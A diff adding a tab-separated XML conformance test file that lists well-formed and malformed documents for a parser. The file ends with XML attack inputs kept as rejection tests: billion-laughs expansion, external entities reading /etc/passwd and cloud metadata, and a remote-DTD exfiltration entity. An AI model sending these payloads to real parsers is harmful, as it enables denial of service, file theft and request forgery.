@@ -1,0 +1,227 @@
+# Documents in the kinds of case the W3C's XML conformance suite has, written out here: each is `wf` (well-formed) or `not`, with a name, why, and the document.
+# In a document, `\n`, `\r`, `\t` and `\\` are those characters and `\xHH` is one byte. A fifth column says how another parser differs, which leaves that case out of the comparison with it.
+# conformance.expect is what `tests/xml/conform.slop` makes of each.
+wf	minimal	an empty element is a whole document	<doc/>
+wf	start-end	a start tag and an end tag	<doc></doc>
+wf	space-in-tags	white space is allowed before the `>` of either tag	<doc ></doc\n>
+wf	space-around	white space, a comment and a line break can surround the root	\n <doc/>\n<!-- after -->\n
+wf	quotes	either quote delimits a value, and holds the other	<doc a="it's" b='say "hi"' c=""/>
+wf	attribute-space	attributes are separated by any white space, and `=` can have it either side	<doc\n\ta = '1'\r\n  b\t=\n"2"\n/>
+wf	gt-is-text	a `>` needs no escaping, in a value or in text	<doc a=">">a > b</doc>
+wf	brackets-are-text	`]]` and `]>` are text until they're `]]>`	<doc>a]]b]>c ]] > ]</doc>
+wf	mixed	text and elements side by side	<p>one <b>two</b> three<br/></p>
+wf	names	a name can start with `_` and go on with digits, `-` and `.`	<_a><a-b.c1 _x="1" a.b-c="2"/></_a>
+wf	names-beyond-ascii	letters of any script are name characters	<caf\xC3\xA9><\xE5\x90\x8D\xE5\x89\x8D \xE5\xB1\x9E\xE6\x80\xA7="\xE5\x80\xA4"/><\xCE\xB1\xCE\xB2\xCE\xB3/></caf\xC3\xA9>
+wf	name-middle-dot	U+00B7 and combining marks can follow a name's first character	<a\xC2\xB7b><e\xCC\x81/></a\xC2\xB7b>
+wf	xml-in-names	a name can start with `xml` as long as it isn't a prefix or a `<?` name	<xml-thing xmlnsfoo="1"><xmlns/></xml-thing>
+wf	nested	elements nest	<a><b><c><d><e><f>deep</f></e></d></c></b></a>
+wf	five-entities	the five entities XML has	<doc a="&lt;&gt;&amp;&quot;&apos;">&lt;&gt;&amp;&quot;&apos;</doc>
+wf	character-references	decimal and hex, to any plane	<doc>&#65;&#x42;&#x63;&#xE6;&#x1F600;&#0065;&#x00041;</doc>
+wf	reference-edges	the first and last characters a reference can name	<doc>&#x9;&#xA;&#xD;&#x20;&#xD7FF;&#xE000;&#xFFFD;&#x10000;&#x10FFFF;</doc>
+wf	no-second-expansion	what a reference makes isn't read again	<doc a="&amp;lt;&#38;#65;">&amp;amp;&#38;lt;&amp;#65;</doc>
+wf	reference-keeps-space	a tab or line break written as a reference stays itself in a value	<doc a="x&#9;y&#10;z&#13;"/>
+wf	carriage-return-reference	`&#13;` in text is a carriage return, where a written one becomes a line feed	<doc>a&#13;\r\nb</doc>
+wf	line-ends	CRLF and a lone CR are each one line feed	<doc>a\r\nb\rc\nd\r\r\n</doc>
+wf	value-space	a tab or line break written in a value is a space, and CRLF is one	<doc a="x\ty\nz\r\nw\rv"/>
+wf	del-and-c1	U+007F and U+0085 are allowed, if discouraged	<doc>\x7F\xC2\x85</doc>
+wf	four-bytes	characters of every UTF-8 length	<doc a="\xC3\xA6\xE2\x82\xAC\xF0\x9F\x98\x80">\xC3\xA6\xE2\x82\xAC\xF0\x9F\x98\x80</doc>
+wf	cdata	markup in a CDATA section is text	<doc><![CDATA[<greeting>&amp;</greeting>]]></doc>
+wf	cdata-brackets	a `]` or `]]` in a CDATA section doesn't end it	<doc><![CDATA[a]]b]c]]]></doc>
+wf	cdata-joins	a CDATA section and the text round it are one piece of text	<doc>a<![CDATA[b]]>c<![CDATA[]]>d</doc>
+wf	cdata-empty	an empty CDATA section is nothing	<doc><![CDATA[]]></doc>
+wf	cdata-split	how `]]>` itself is written	<doc><![CDATA[]]]]><![CDATA[>]]></doc>
+wf	cdata-line-ends	line ends are made line feeds in a CDATA section too	<doc><![CDATA[a\r\nb\rc]]></doc>
+wf	comments	comments anywhere outside a tag, with single dashes, markup and quotes in them	<!-- a - b -> c --><doc><!----><!-- <x a='> & ]]> --></doc><!-- z -->
+wf	instructions	a `<?` before, in and after the root	<?before data?><doc><?p?><?q  spaced  data ?><?r a>b?c ?></doc><?after?>
+wf	declaration	the declaration, with only a version	<?xml version="1.0"?><doc/>
+wf	declaration-full	version, encoding and standalone, in single quotes	<?xml version='1.0' encoding='UTF-8' standalone='yes'?><doc/>
+wf	declaration-spaced	white space around `=` and before `?>`	<?xml version = "1.0" standalone\n=\n"no" ?>\n<doc/>
+wf	encoding-name-case	an encoding's name in any case	<?xml version="1.0" encoding="utf-8"?><doc/>
+wf	ascii	US-ASCII is UTF-8 that happens to stay below 0x80	<?xml version="1.0" encoding="US-ASCII"?><doc>plain</doc>
+wf	doctype	a DOCTYPE naming the root	<!DOCTYPE doc><doc/>
+wf	doctype-system	a system identifier is never fetched	<?xml version="1.0"?>\n<!DOCTYPE doc SYSTEM "http://example.invalid/doc.dtd">\n<doc/>
+wf	doctype-public	a public identifier, as XHTML has	<!DOCTYPE html PUBLIC "-//W3C//DTD XHTML 1.0 Strict//EN" "http://www.w3.org/TR/xhtml1/DTD/xhtml1-strict.dtd"><html/>
+wf	doctype-subset	an internal subset is skipped whole	<!DOCTYPE doc [\n<!ELEMENT doc (#PCDATA)>\n<!ATTLIST doc id ID #IMPLIED>\n]>\n<doc>x</doc>
+wf	doctype-tricky	quotes, comments and `<?`s in a subset can hold `>` and `]`	<!DOCTYPE doc [<!-- ' ]> " --><?p ]> ' ?><!ENTITY e "a>b]'"><!ENTITY f ']>"'>]><doc/>
+wf	doctype-quoted-gt	a `>` in a system identifier doesn't end the DOCTYPE	<!DOCTYPE doc SYSTEM 'a>b"]['><doc/>
+wf	doctype-unused-entity	an entity that's declared and never used changes nothing	<!DOCTYPE doc [<!ENTITY e "v">]><doc/>
+wf	doctype-default	an attribute default from a DOCTYPE isn't applied, as it isn't read	<!DOCTYPE doc [<!ATTLIST doc a CDATA "v">]><doc/>	expat reads the subset and gives `doc` its `a`
+wf	ns-default	a default namespace covers the element and those in it, not attributes	<a xmlns="urn:one" k="v"><b/></a>
+wf	ns-prefix	a prefix stands for a namespace on the element that declares it and those in it	<x:a xmlns:x="urn:one" x:k="v"><x:b/><c/></x:a>
+wf	ns-override	a declaration further in replaces one further out	<a xmlns="urn:one" xmlns:p="urn:p1"><b xmlns="urn:two" xmlns:p="urn:p2"><p:c/></b><p:d/></a>
+wf	ns-undeclare	`xmlns=""` takes the default namespace away	<a xmlns="urn:one"><b xmlns=""><c/></b></a>
+wf	ns-same-local	two attributes can share a local name in different namespaces	<a xmlns:x="urn:one" xmlns:y="urn:two" x:k="1" y:k="2" k="3"/>
+wf	ns-xml-prefix	`xml` needs no declaration, and can be given its own	<a xml:lang="en"><b xmlns:xml="http://www.w3.org/XML/1998/namespace" xml:space="preserve"> </b></a>
+wf	ns-two-prefixes	two prefixes for one namespace are the same name	<x:a xmlns:x="urn:one" xmlns:y="urn:one"><y:a/></x:a>
+wf	ns-same-name-again	one name written the same way is in another namespace where the default is another, and back in the first after	<a xmlns="urn:one"><b/><c xmlns="urn:two"><b/></c><b/></a>
+wf	ns-same-prefix-again	one prefixed name means what its prefix stands for where it's written, in and out of a redeclaration	<a xmlns:p="urn:one"><p:b p:k="1"/><c xmlns:p="urn:two"><p:b p:k="2"/></c><p:b p:k="3"/></a>
+wf	ns-xmlns-as-local	an attribute in a namespace can be called `xmlns`, which declares nothing	<a xml:xmlns="urn:one" xmlns:p="urn:p" p:xmlns="urn:two"/>
+wf	ns-after-use	a declaration can come after the attribute that uses it, in the same tag	<x:a x:k="v" xmlns:x="urn:one"/>
+wf	bom-utf8	a UTF-8 byte order mark	\xEF\xBB\xBF<doc>\xC3\xA6</doc>
+wf	utf16-le	UTF-16, low byte first	\xFF\xFE<\x00?\x00x\x00m\x00l\x00 \x00v\x00e\x00r\x00s\x00i\x00o\x00n\x00=\x00"\x001\x00.\x000\x00"\x00 \x00e\x00n\x00c\x00o\x00d\x00i\x00n\x00g\x00=\x00"\x00U\x00T\x00F\x00-\x001\x006\x00"\x00?\x00>\x00<\x00d\x00o\x00c\x00 \x00a\x00=\x00"\x00\xE6\x00"\x00>\x00\xAC =\xD8\x00\xDE<\x00/\x00d\x00o\x00c\x00>\x00
+wf	utf16-be	UTF-16, high byte first, with no declaration	\xFE\xFF\x00<\x00d\x00o\x00c\x00>\x00\xE6\x00\xF8\x00\xE5\x00 \xD8=\xDE\x00\x00<\x00/\x00d\x00o\x00c\x00>
+wf	latin1	ISO-8859-1, as the declaration says	<?xml version="1.0" encoding="ISO-8859-1"?><doc a="\xE6">bl\xE5b\xE6rsyltet\xF8y \xA0\xFF</doc>
+wf	windows-1252	Windows-1252, whose 0x80 to 0x9F are punctuation	<?xml version="1.0" encoding="windows-1252"?><doc>\x80 \x93quoted\x94 \x85 \xE6</doc>
+not	empty	a document has a root element	
+not	only-space	white space isn't a document	 \n\t 
+not	only-text	text has to be inside an element	hello
+not	only-comment	a comment isn't a root element	<!-- nothing -->
+not	only-declaration	a declaration isn't a root element	<?xml version="1.0"?>
+not	unclosed-root	every element is closed	<doc>
+not	unclosed-inner	an element is closed before the one around it	<a><b></a>
+not	wrong-end	an end tag names the element that's open	<a></b>
+not	overlap	elements nest, and don't overlap	<a><b></a></b>
+not	end-only	an end tag closes something	</a>
+not	end-twice	an element is closed once	<a></a></a>
+not	two-roots	a document has one root	<a/><b/>
+not	root-after-comment	a comment after the root doesn't make room for another	<a/><!-- c --><b/>
+not	text-before	text can't come before the root	x<a/>
+not	text-after	text can't come after the root	<a/>x
+not	reference-after	a reference is text, so it can't come after the root either	<a/>&#32;
+not	case-differs	names are compared exactly	<a></A>
+not	cut-in-tag	a document can't end in a tag	<a
+not	cut-in-end-tag	a document can't end in an end tag	<a></a
+not	cut-in-value	a document can't end in a value	<a b="x/>
+not	cut-after-lt	a document can't end with `<`	<a><
+not	space-after-lt	the name follows `<` directly	< a/>
+not	space-after-slash	the name follows `</` directly	<a></ a>
+not	digit-first	a name can't start with a digit	<1a/>
+not	dash-first	a name can't start with `-`	<-a/>
+not	dot-first	a name can't start with `.`	<.a/>
+not	bare-lt	a `<` in text is written `&lt;`	<a>1 < 2</a>
+not	lt-then-digit	a `<` in text is written `&lt;`, even where no name could follow	<a>a<3</a>
+not	attribute-no-value	an attribute has a value	<a b></a>
+not	attribute-no-equals	an attribute's value follows `=`	<a b "1"/>
+not	attribute-unquoted	a value is in quotes	<a b=c/>
+not	attribute-twice	an attribute is given once	<a b="1" b="2"/>
+not	attribute-no-space	attributes have white space between them	<a b="1"c="2"/>
+not	attribute-quotes-differ	a value ends with the quote it started with	<a b='1"/>
+not	attribute-lt	a `<` in a value is written `&lt;`	<a b="<"/>
+not	attribute-in-end-tag	an end tag has no attributes	<a></a b="1">
+not	slash-then-space	`/>` is written together	<a/ >
+not	slash-twice	`/>` is written once	<a//>
+not	tag-in-tag	a tag is closed before another opens	<a <b/>
+not	attribute-name-digit	an attribute's name can't start with a digit	<a 1b="x"/>
+not	markup-declaration	a declaration such as `<!ELEMENT` belongs in a DOCTYPE, which isn't read	<!ELEMENT a ANY><a/>
+not	lt-bang	`<!` starts a comment, a CDATA section or a DOCTYPE	<a><!x></a>
+not	bare-amp	an `&` in text is written `&amp;`	<a>fish & chips</a>
+not	amp-at-end	an `&` in text is written `&amp;`, at the end too	<a>&</a>
+not	amp-no-semicolon	a reference ends with `;`	<a>&amp</a>
+not	amp-empty	a reference has a name	<a>&;</a>
+not	amp-in-value	an `&` in a value is written `&amp;`	<a b="x&y"/>
+not	unknown-entity	only the five entities exist	<a>&nbsp;</a>
+not	unknown-entity-in-value	only the five entities exist, in a value too	<a b="&copy;"/>
+not	entity-case	an entity's name is compared exactly	<a>&LT;</a>
+not	reference-empty	a character reference has digits	<a>&#;</a>
+not	reference-empty-hex	a hex character reference has digits	<a>&#x;</a>
+not	reference-bad-digit	a decimal reference has only decimal digits	<a>&#6A;</a>
+not	reference-bad-hex	a hex reference has only hex digits	<a>&#xZZ;</a>
+not	reference-capital-x	the `x` of a hex reference is lower case	<a>&#X41;</a>
+not	reference-unfinished	a character reference ends with `;`	<a>&#65</a>
+not	reference-nul	U+0000 isn't a character a document can hold	<a>&#0;</a>
+not	reference-control	a control character can't be written as a reference either	<a>&#8;</a>
+not	reference-control-in-value	a control character can't be written as a reference in a value	<a b="&#x1F;"/>
+not	reference-surrogate	half of a UTF-16 pair isn't a character	<a>&#xD800;</a>
+not	reference-fffe	U+FFFE isn't a character	<a>&#xFFFE;</a>
+not	reference-ffff	U+FFFF isn't a character	<a>&#xFFFF;</a>
+not	reference-too-big	past U+10FFFF there are no characters	<a>&#x110000;</a>
+not	reference-huge	a number of any size is still not a character	<a>&#99999999999999999999999;</a>
+not	control	a control character can't be in text	<a>\x01</a>
+not	control-nul	a NUL can't be in a document	<a>\x00</a>
+not	control-form-feed	a form feed isn't white space in XML	<a>\x0C</a>
+not	control-in-value	a control character can't be in a value	<a b="\x1B"/>
+not	control-in-comment	a control character can't be in a comment	<a><!-- \x02 --></a>
+not	control-in-cdata	a control character can't be in a CDATA section	<a><![CDATA[\x03]]></a>
+not	control-in-instruction	a control character can't be in a `<?`	<a><?p \x04?></a>
+not	control-in-tag	a control character can't be white space in a tag	<a\x0B/>
+not	fffe	U+FFFE can't be in a document	<a>\xEF\xBF\xBE</a>
+not	ffff-in-value	U+FFFF can't be in a value	<a b="\xEF\xBF\xBF"/>
+not	bad-utf8	0xFF is never part of UTF-8	<a>\xFF</a>
+not	bad-utf8-overlong	a character has to be written in as few bytes as it takes	<a>\xC0\xAF</a>
+not	bad-utf8-surrogate	a surrogate isn't a character, in UTF-8 either	<a>\xED\xA0\x80</a>
+not	bad-utf8-cut	a character cut short	<a>\xE2\x82</a>
+not	bad-utf8-at-end	a character cut short by the end of the document	<a/>\xE2\x82
+not	bad-utf8-in-name	a name is UTF-8 too	<a\xFE/>
+not	latin1-undeclared	ISO-8859-1 bytes with nothing saying so aren't UTF-8	<a>\xE6\xF8\xE5</a>
+not	cdata-end-in-text	`]]>` can't be in text	<a>x]]>y</a>
+not	cdata-end-alone	`]]>` can't be in text, at the very start either	<a>]]></a>
+not	comment-double-dash	`--` can't be in a comment	<a><!-- a -- b --></a>
+not	comment-triple-end	a comment can't end with `--->`	<a><!-- a ---></a>
+not	comment-too-short	`<!-->` isn't a comment	<a><!--></a>
+not	comment-too-short-2	`<!--->` isn't a comment	<a><!---></a>
+not	comment-unclosed	a comment is closed	<a><!-- x</a>
+not	comment-one-dash	a comment starts with two dashes	<a><!- x --></a>
+not	comment-in-tag	a comment can't be inside a tag	<a <!-- c -->/>
+not	cdata-before-root	a CDATA section is text, so it goes inside the root	<![CDATA[x]]><a/>
+not	cdata-after-root	a CDATA section is text, so it can't follow the root	<a/><![CDATA[x]]>
+not	cdata-unclosed	a CDATA section is closed	<a><![CDATA[x]]</a>
+not	cdata-lower-case	`CDATA` is in capitals	<a><![cdata[x]]></a>
+not	cdata-spaced	`<![CDATA[` is written together	<a><![ CDATA[x]]></a>
+not	instruction-no-name	a `<?` has a name	<a><??></a>
+not	instruction-space-first	a `<?` name follows it directly	<a><? p?></a>
+not	instruction-unclosed	a `<?` is closed with `?>`	<a><?p x></a>
+not	instruction-junk	a `<?` name is followed by white space	<a><?p+x?></a>
+not	instruction-xml-inside	`<?xml` is only for the declaration	<a><?xml version="1.0"?></a>
+not	instruction-xml-capitals	`xml` in any case is kept for XML itself	<?XML version="1.0"?><a/>
+not	instruction-xml-mixed	`xml` in any case is kept for XML itself, inside the root too	<a><?XmL x?></a>
+not	declaration-after-space	the declaration is the very first thing	 <?xml version="1.0"?><a/>
+not	declaration-after-line	the declaration is the very first thing, not the first on line 2	\n<?xml version="1.0"?><a/>
+not	declaration-after-comment	the declaration comes before any comment	<!-- c --><?xml version="1.0"?><a/>
+not	declaration-twice	there's one declaration	<?xml version="1.0"?><?xml version="1.0"?><a/>
+not	declaration-empty	a declaration has a version	<?xml?><a/>
+not	declaration-no-version	a declaration starts with the version	<?xml encoding="UTF-8"?><a/>
+not	declaration-version-2	there's no XML 2.0	<?xml version="2.0"?><a/>	expat reads any version as 1.0
+not	declaration-version-1.1	XML 1.1 has other rules for characters and line ends, and isn't read	<?xml version="1.1"?><a/>	expat and libxml2 read 1.1
+not	declaration-version-empty	the version can't be empty	<?xml version=""?><a/>
+not	declaration-order	encoding comes before standalone	<?xml version="1.0" standalone="yes" encoding="UTF-8"?><a/>
+not	declaration-standalone	standalone is `yes` or `no`	<?xml version="1.0" standalone="maybe"?><a/>
+not	declaration-standalone-case	standalone is `yes` or `no`, in lower case	<?xml version="1.0" standalone="YES"?><a/>
+not	declaration-unknown	a declaration has nothing else in it	<?xml version="1.0" valid="yes"?><a/>
+not	declaration-unquoted	a declaration's values are in quotes	<?xml version=1.0?><a/>
+not	declaration-no-space	a declaration's parts have white space between them	<?xml version="1.0"encoding="UTF-8"?><a/>
+not	declaration-capitals	a declaration's names are in lower case	<?xml VERSION="1.0"?><a/>
+not	declaration-encoding-empty	an encoding has a name	<?xml version="1.0" encoding=""?><a/>
+not	declaration-encoding-digit	an encoding's name starts with a letter	<?xml version="1.0" encoding="8859-1"?><a/>
+not	doctype-no-name	a DOCTYPE names the root	<!DOCTYPE><a/>
+not	doctype-twice	there's one DOCTYPE	<!DOCTYPE a><!DOCTYPE a><a/>
+not	doctype-after-root	a DOCTYPE comes before the root	<a/><!DOCTYPE a>
+not	doctype-in-root	a DOCTYPE can't be inside the root	<a><!DOCTYPE a></a>
+not	doctype-unclosed	a DOCTYPE's subset is closed	<!DOCTYPE a [ <!ELEMENT a ANY> <a/>
+not	doctype-lower-case	`DOCTYPE` is in capitals	<!doctype a><a/>
+not	doctype-before-declaration	the declaration comes before the DOCTYPE	<!DOCTYPE a><?xml version="1.0"?><a/>
+not	ns-undeclared	a prefix is declared	<x:a/>
+not	ns-undeclared-attribute	an attribute's prefix is declared	<a x:b="1"/>
+not	ns-out-of-scope	a declaration covers its element and no more	<a><b xmlns:x="urn:one"/><x:c/></a>
+not	ns-two-colons	a name has one `:` at most	<a:b:c xmlns:a="urn:one"/>
+not	ns-colon-first	a prefix can't be empty	<:a/>
+not	ns-colon-last	a name follows the prefix	<a: xmlns:a="urn:one"/>
+not	ns-local-digit	what follows the prefix is a name, so it can't start with a digit	<a:1 xmlns:a="urn:one"/>
+not	ns-declare-xmlns	`xmlns` can't be declared	<a xmlns:xmlns="urn:one"/>
+not	ns-xmlns-element	`xmlns` can't be an element's prefix	<xmlns:a/>
+not	ns-xml-wrong	`xml` can't stand for another namespace	<a xmlns:xml="urn:one"/>
+not	ns-xml-taken	another prefix can't stand for `xml`'s namespace	<a xmlns:x="http://www.w3.org/XML/1998/namespace"/>
+not	ns-xml-default	`xml`'s namespace can't be the default	<a xmlns="http://www.w3.org/XML/1998/namespace"/>
+not	ns-xmlns-uri	nothing can stand for the namespace of `xmlns` itself	<a xmlns:x="http://www.w3.org/2000/xmlns/"/>
+not	ns-undeclare-prefix	a prefix can't be taken away, only the default	<a xmlns:x="urn:one"><b xmlns:x=""/></a>
+not	ns-empty-prefix-declared	`xmlns:` declares a prefix, which has a name	<a xmlns:="urn:one"/>
+not	ns-prefix-digit	a prefix is a name, so it can't start with a digit	<a xmlns:1x="urn:one"/>
+not	ns-same-attribute	two prefixes for one namespace make two attributes one	<a xmlns:x="urn:one" xmlns:y="urn:one" x:k="1" y:k="2"/>
+not	ns-declared-twice	a prefix is declared once on an element	<a xmlns:x="urn:one" xmlns:x="urn:two"/>
+not	ns-attribute-two-colons	an attribute's name has one `:` at most	<a xmlns:x="urn:one" x:y:z="1"/>
+not	ns-instruction-colon	a `<?` name has no `:`	<a><?x:y z?></a>
+not	encoding-unknown	an encoding this doesn't read is named	<?xml version="1.0" encoding="EBCDIC-CP-US"?><a/>
+not	encoding-shift-jis	an encoding this doesn't read is named	<?xml version="1.0" encoding="Shift_JIS"?><a>\x83e</a>	it depends on which encodings a parser was built with
+not	utf16-no-mark	UTF-16 starts with a byte order mark	<\x00?\x00x\x00m\x00l\x00 \x00v\x00e\x00r\x00s\x00i\x00o\x00n\x00=\x00"\x001\x00.\x000\x00"\x00 \x00e\x00n\x00c\x00o\x00d\x00i\x00n\x00g\x00=\x00"\x00U\x00T\x00F\x00-\x001\x006\x00"\x00?\x00>\x00<\x00a\x00/\x00>\x00	expat goes by the first bytes
+not	utf16-said-not-meant	a document that says UTF-16 and is plainly not	<?xml version="1.0" encoding="UTF-16"?><a/>
+not	utf16-odd	UTF-16 comes in pairs of bytes	\xFF\xFE<\x00a\x00/\x00>\x00\x00
+not	utf16-lone-surrogate	half of a UTF-16 pair with no other half	\xFF\xFE<\x00a\x00>\x00\x00\xD8<\x00/\x00a\x00>\x00
+not	utf16-low-first	the second half of a UTF-16 pair with no first	\xFE\xFF\x00<\x00a\x00>\xDC\x00\x00<\x00/\x00a\x00>
+not	utf16-says-utf8	a byte order mark and a declaration that disagree	\xFF\xFE<\x00?\x00x\x00m\x00l\x00 \x00v\x00e\x00r\x00s\x00i\x00o\x00n\x00=\x00"\x001\x00.\x000\x00"\x00 \x00e\x00n\x00c\x00o\x00d\x00i\x00n\x00g\x00=\x00"\x00U\x00T\x00F\x00-\x008\x00"\x00?\x00>\x00<\x00a\x00/\x00>\x00
+not	utf8-mark-says-latin1	a UTF-8 byte order mark and a declaration that disagree	\xEF\xBB\xBF<?xml version="1.0" encoding="ISO-8859-1"?><a/>	expat goes by the mark
+not	utf32	UTF-32 isn't read	\xFF\xFE\x00\x00<\x00\x00\x00a\x00\x00\x00/\x00\x00\x00>\x00\x00\x00
+not	attack-billion-laughs	entities that expand to entities, a thousand million times over	<?xml version="1.0"?>\n<!DOCTYPE lolz [\n <!ENTITY lol "lol">\n <!ENTITY lol1 "&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;&lol;">\n <!ENTITY lol2 "&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;&lol1;">\n <!ENTITY lol3 "&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;&lol2;">\n <!ENTITY lol4 "&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;&lol3;">\n <!ENTITY lol5 "&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;&lol4;">\n <!ENTITY lol6 "&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;&lol5;">\n <!ENTITY lol7 "&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;&lol6;">\n <!ENTITY lol8 "&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;&lol7;">\n <!ENTITY lol9 "&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;&lol8;">\n]>\n<lolz>&lol9;</lolz>	other parsers expand these, up to a limit of their own
+not	attack-external-entity	an entity that names a file to read	<?xml version="1.0"?>\n<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "file:///etc/passwd"> ]>\n<foo>&xxe;</foo>	other parsers know the entity, and may read the file
+not	attack-external-in-value	an entity that names a URL to fetch, used in a value	<!DOCTYPE foo [ <!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/"> ]>\n<foo bar="&xxe;"/>	other parsers know the entity
+not	attack-parameter-entity	a parameter entity that pulls in a remote DTD, with the entity it would have declared	<!DOCTYPE foo [ <!ENTITY % remote SYSTEM "http://example.invalid/evil.dtd"> %remote; ]>\n<foo>&send;</foo>	other parsers may fetch the DTD
+not	attack-internal-entity	an ordinary declared entity is unknown too	<!DOCTYPE doc [<!ENTITY e "v">]><doc>&e;</doc>	other parsers expand it
+not	attack-quadratic	one long entity used many times is unknown too	<!DOCTYPE doc [<!ENTITY a "aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa">]><doc>&a;&a;&a;&a;&a;&a;&a;&a;</doc>	other parsers expand it
